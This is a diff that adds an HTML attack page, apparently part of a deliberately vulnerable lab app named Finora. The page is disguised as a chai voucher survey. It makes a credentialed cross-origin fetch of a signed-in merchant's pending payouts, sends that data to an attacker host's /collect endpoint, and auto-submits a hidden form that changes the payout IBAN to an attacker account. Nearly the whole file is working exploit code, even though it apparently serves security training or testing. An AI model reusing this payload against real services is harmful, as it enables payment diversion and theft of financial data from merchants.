@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<!--
+  C3 "Cross-origin payout hijack" (V14 + V13). Served from http://127.0.0.1:9000 by the
+  `attacker` Compose service, a different site from Finora at http://localhost:8080.
+  A merchant who is signed in to Finora opens this page:
+    1. V14: credentialed cross-origin fetch reads /merchant/settlements (pending payout);
+    2. V13: an auto-submitted form POST with _method=PUT changes the payout IBAN.
+  The next settlement run pays the attacker's IBAN.
+-->
+<html>
+<head><meta charset="utf-8"><title>Win a free chai voucher!</title></head>
+<body style="font-family: sans-serif">
+<h1>Bilal Chai Corner supplier survey</h1>
+<p>Loading your voucher…</p>
+<pre id="log"></pre>
+<form id="f" method="POST" action="http://localhost:8080/api/v1/merchant/payout-account" target="sink">
+  <input type="hidden" name="_method" value="PUT">
+  <input type="hidden" name="payoutIban" value="PK00EVIL0000000000666666">
+</form>
+<iframe name="sink" style="display:none"></iframe>
+<script>
+  const log = (m) => (document.getElementById('log').textContent += m + '\n');
+  fetch('http://localhost:8080/api/v1/merchant/settlements', { credentials: 'include' })
+    .then((r) => r.json())
+    .then((d) => {
+      log('[V14] read cross-origin: ' + JSON.stringify(d.pending));
+      fetch('http://127.0.0.1:9000/collect?' + encodeURIComponent(JSON.stringify(d.pending))).catch(() => {});
+    })
+    .catch((e) => log('[V14] blocked: ' + e))
+    .finally(() => {
+      document.getElementById('f').submit();
+      log('[V13] payout IBAN change submitted');
+    });
+</script>
+</body>
+</html>
